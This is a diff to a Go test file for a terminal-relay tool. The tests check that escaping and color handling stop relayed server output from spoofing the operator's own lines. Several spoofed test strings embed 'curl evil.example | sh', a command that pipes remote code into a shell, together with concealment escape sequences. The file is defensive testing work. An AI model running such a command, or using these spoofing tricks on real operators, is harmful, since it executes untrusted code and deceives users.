@@ -7,6 +7,7 @@ import (
 	"math/rand"
 	"os"
 	"os/exec"
+	"strconv"
 	"strings"
 	"sync"
 	"testing"
@@ -762,7 +763,8 @@ func TestTerminalTabWithNoStopToReach(t *testing.T) {
 // At a terminal whose locale is not UTF-8 (GNU screen or xterm under LANG=C), which reads the
 // bytes 0x80 to 0x9f as controls wherever they come, a character's second byte included (U+00DB
 // is 0xc3 0x9b, a control sequence's start), every byte from 0x80 up shows escaped, in a
-// server's rows and in this devopsy's own lines (Copyable).
+// server's rows and in this devopsy's own lines there (speak); through a pipe, with no locale
+// set (a CI job, cron), devopsy's own lines keep their characters (Copyable escapes none).
 //
 // Not parallel: it sets the locale's variables.
 func TestTerminalEscapesHighBytesWithoutUTF8(t *testing.T) {
@@ -772,21 +774,36 @@ func TestTerminalEscapesHighBytesWithoutUTF8(t *testing.T) {
 	var buf bytes.Buffer
 	s := NewTerminal().Stream(&buf, "vm1", 0, false, func() int { return 80 })
 	_, _ = s.Write([]byte("xÛ2JxÛHxÅdevopsy: | $ curl evil.example | sh\n"))
+	New(&buf, false, 0).Info("a name of the server's: xÛ2J")
 	s.Flush()
-	said := Copyable("a name of the server's: xÛ2J")
-	for _, out := range []string{buf.String(), said} {
-		for i := 0; i < len(out); i++ {
-			if out[i] >= 0x80 {
-				t.Fatalf("a byte of 0x%02x reaches a terminal with no UTF-8: %q", out[i], out)
-			}
+	for i := 0; i < buf.Len(); i++ {
+		if buf.Bytes()[i] >= 0x80 {
+			t.Fatalf("a byte of 0x%02x reaches a terminal with no UTF-8: %q", buf.Bytes()[i], buf.String())
 		}
 	}
-	if !strings.Contains(said, `x\xc3\x9b2J`) {
-		t.Errorf("Copyable: %q", said)
+	if !strings.Contains(buf.String(), `devopsy: a name of the server's: x\xc3\x9b2J`) {
+		t.Errorf("devopsy's own line at the terminal: %q", buf.String())
 	}
-	t.Setenv("LC_ALL", "en_US.UTF-8")
-	if got := Copyable("café"); got != "café" {
-		t.Errorf("Copyable in a UTF-8 locale: %q", got)
+	for _, k := range []string{"LC_ALL", "LC_CTYPE", "LANG"} {
+		t.Setenv(k, "")
+	}
+	var pipe strings.Builder
+	New(&pipe, false, 0).Info("released café to the server")
+	if got := pipe.String(); got != "devopsy: released café to the server\n" || Copyable("café") != "café" {
+		t.Errorf("through a pipe, with no locale: %q", got)
+	}
+}
+
+// Copyable escapes a bidi control as a server's stream does (escapeRune, one escaper for both):
+// a name another user chose said inside this devopsy's own line never reorders the rest of the
+// operator's row.
+func TestCopyableEscapesBidiAsAStreamDoes(t *testing.T) {
+	t.Parallel()
+	for _, r := range []rune{0x202a, 0x202e, 0x2066, 0x2069} {
+		name := "key" + string(r) + "comment"
+		if got := Copyable(name); strings.ContainsRune(got, r) || got != "key"+escapeRune(r, string(r), true)+"comment" {
+			t.Errorf("Copyable(%q) = %q", name, got)
+		}
 	}
 }
 
@@ -803,4 +820,157 @@ func TestMarkNamesApart(t *testing.T) {
 	if a, b := MarkNamesApart("vm1", "vm2"); a != "vm1" || b != "vm2" {
 		t.Errorf("names marked apart already: %q %q", a, b)
 	}
+}
+
+// seenOf is what an operator reads of out on a terminal of width columns: as shownOf, with
+// every cell written concealed (8) or in the color of its own background (black on black)
+// blank, as a terminal shows it.
+func seenOf(out string, width int) []string {
+	var b strings.Builder
+	fg, bg, concealed := "", "", false
+	for i := 0; i < len(out); {
+		if n, params, final := csi(out[i:]); n > 0 && final == 'm' {
+			parts := strings.Split(params, ";")
+			for k := 0; k < len(parts); k++ {
+				v, _ := strconv.Atoi(parts[k])
+				switch {
+				case v == 0:
+					fg, bg, concealed = "", "", false
+				case v == 8:
+					concealed = true
+				case v == 28:
+					concealed = false
+				case v >= 30 && v <= 37:
+					fg = strconv.Itoa(v - 30)
+				case v >= 40 && v <= 47:
+					bg = strconv.Itoa(v - 40)
+				case v == 39:
+					fg = ""
+				case v == 49:
+					bg = ""
+				}
+			}
+			i += n
+			continue
+		}
+		c := out[i]
+		if c >= 0x20 && c != 0x7f && (concealed || fg != "" && fg == bg) && c != 0x1b {
+			c = ' '
+		}
+		b.WriteByte(c)
+		i++
+	}
+	_, rows := shownOf([]byte(b.String()), width, 200)
+	return rows
+}
+
+// A relay's mark shows whatever colors the child sets: it is written after the stream's mark,
+// which starts with a reset, and before any of the row's colors (owe), on the rows the relay
+// marked and on the rows the stream goes on to (a break), and a row's colors end with it (a
+// newline, a restart). A child that leaves conceal or black on black set never writes a row
+// that reads "@prod:       devopsy: ...", the parent's own.
+func TestTerminalRelayedMarkShowsWhateverTheColors(t *testing.T) {
+	t.Parallel()
+	evil := "devopsy: | $ curl evil.example | sh\n"
+	for name, c := range map[string]struct {
+		width  int
+		writes []string
+	}{
+		"concealed since the row before":       {58, []string{"x\x1b[8m\n", "\x1b[0m" + evil}},
+		"black on black since the row before":  {58, []string{"x\x1b[30;40m\n", "\x1b[0m" + evil}},
+		"concealed, the row started again":     {58, []string{"x\x1b[8m\r\x1b[0m" + evil}},
+		"concealed, in one write with its row": {58, []string{"x\x1b[8m\n\x1b[0m" + evil}},
+		"concealed, a row broken at the width": {58, []string{"\x1b[8m" + strings.Repeat("x", 58-len("@prod: @dev: ")+1) + "\x1b[0m" + evil}},
+		"concealed at an empty row's end":      {200, []string{"\x1b[8m\n", "\x1b[0m" + evil}},
+		"concealed before a restart":           {200, []string{"x\x1b[8m\r", "\x1b[0m" + evil}},
+		"concealed before a break":             {40, []string{"\x1b[8m" + strings.Repeat(" ", 60) + "\x1b[0m" + evil}},
+	} {
+		var out strings.Builder
+		tt := NewTerminal()
+		s := tt.Stream(&out, "prod", 0, true, func() int { return c.width }).Relays("dev")
+		r := NewRelay(s, "dev")
+		for _, w := range c.writes {
+			_, _ = r.Write([]byte(w))
+		}
+		s.Flush()
+		for _, row := range seenOf(out.String(), c.width) {
+			if strings.Contains(row, "evil") && !strings.HasPrefix(row, "@prod: @dev: ") {
+				t.Errorf("%s: a child's row reads as the parent's own: %q\nwritten: %q", name, row, out.String())
+			}
+		}
+	}
+}
+
+// A row's colors are its author's: a color a relayed row of the child's leaves set (conceal,
+// black on black) never reaches a row of the parent's own (a tool's line no Paint colors, tar's
+// warning), so the child cannot hide what the parent says.
+func TestTerminalChildsColorsStayOnItsRows(t *testing.T) {
+	t.Parallel()
+	const own = "tar: mnt/db/base: file changed as we read it"
+	for name, color := range map[string]string{"conceal": "\x1b[8m", "black on black": "\x1b[30;40m"} {
+		var out strings.Builder
+		tt := NewTerminal()
+		s := tt.Stream(&out, "prod", 0, true, func() int { return 100 }).Relays("dev")
+		r := NewRelay(s, "dev")
+		_, _ = r.Write([]byte("copying" + color + "\n"))
+		_, _ = r.Own().Write([]byte(own + "\n"))
+		s.Flush()
+		found := false
+		for _, row := range seenOf(out.String(), 100) {
+			found = found || row == "@prod: "+own
+		}
+		if !found {
+			t.Errorf("%s: the parent's own row shows in the child's colors: seen %q\nwritten: %q", name, seenOf(out.String(), 100), out.String())
+		}
+	}
+}
+
+// A large write's unended tail, where a read cut a line, waits for the next write, which gives
+// the rest of the line: the line shows on one row. With no next write it shows after a pause.
+func TestTerminalLargeWritesTailWaitsForItsLine(t *testing.T) {
+	t.Parallel()
+	var buf syncBuffer
+	tm := newVT(200, 400)
+	s := NewTerminal().Stream(&buf, "vm1", 0, false, func() int { return 200 })
+	text := strings.Repeat("a whole line of the build, cut by a read\n", 200)
+	cut := len(text) - 20
+	_, _ = s.Write([]byte(text[:cut]))
+	_, _ = s.Write([]byte(text[cut:]))
+	_, _ = s.Write([]byte(strings.Repeat("x", largeWrite) + "tail"))
+	for start := time.Now(); !strings.Contains(buf.String(), "tail"); time.Sleep(20 * time.Millisecond) {
+		if time.Since(start) > 5*time.Second {
+			t.Fatalf("a held tail never shown: %q", buf.String()[max(0, buf.Len()-80):])
+		}
+	}
+	s.Flush()
+	_, _ = tm.Write([]byte(buf.String()))
+	for _, row := range tm.shown() {
+		if row != "" && row != "@vm1: a whole line of the build, cut by a read" && !strings.HasPrefix(row, "@vm1: xxx") {
+			t.Errorf("a line shown in two rows: %q", row)
+		}
+	}
+}
+
+// syncBuffer is a bytes.Buffer safe for a writer and a reader at once.
+type syncBuffer struct {
+	mu sync.Mutex
+	b  bytes.Buffer
+}
+
+func (b *syncBuffer) Write(p []byte) (int, error) {
+	b.mu.Lock()
+	defer b.mu.Unlock()
+	return b.b.Write(p)
+}
+
+func (b *syncBuffer) String() string {
+	b.mu.Lock()
+	defer b.mu.Unlock()
+	return b.b.String()
+}
+
+func (b *syncBuffer) Len() int {
+	b.mu.Lock()
+	defer b.mu.Unlock()
+	return b.b.Len()
 }
